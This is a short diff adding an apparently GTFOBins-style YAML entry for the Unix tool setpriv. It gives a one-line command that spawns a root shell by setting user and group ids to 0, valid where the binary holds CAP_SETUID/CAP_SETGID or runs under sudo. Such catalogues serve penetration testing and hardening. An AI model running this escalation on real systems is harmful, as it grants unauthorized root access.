@@ -1,0 +1,14 @@
+---
+functions:
+  shell:
+  - code: |-
+      setpriv --reuid=0 --regid=0 --init-groups /bin/sh
+    comment: |-
+      `setpriv` runs the given command with the requested user and group ids; setting them to `0` yields a root shell when it is executed with sufficient privileges.
+    contexts:
+      capabilities:
+        list:
+        - CAP_SETUID
+        - CAP_SETGID
+      sudo:
+...
